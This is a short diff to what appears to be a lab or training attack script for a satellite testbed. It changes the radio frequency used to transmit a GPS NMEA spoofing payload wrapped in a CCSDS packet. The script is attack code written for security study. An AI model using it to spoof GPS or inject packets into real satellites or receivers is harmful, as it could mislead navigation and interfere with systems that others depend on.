@@ -15,8 +15,8 @@ from pwnsat_packets import build_ccsds_packet
 
 def main():
     print("[+] Attack 04: Real GPS L1 Spoofing (Over-The-Air RF Variant)")
-    rf = FlatSatRF(freq=916000000)
-    print("[*] Transmitting GPS NMEA spoofing payload over RF (916.0 MHz)...")
+    rf = FlatSatRF(freq=433175000)
+    print("[*] Transmitting GPS NMEA spoofing payload over RF (433.175 MHz)...")
     nmea_spoof = b"$GPGGA,123519,4807.038,N,01131.000,E,1,08,0.9,545.4,M,46.9,M,,*47\r\n"
     pkt = build_ccsds_packet(apid=0x004, payload=nmea_spoof)
     rf.transmit_rf(pkt)
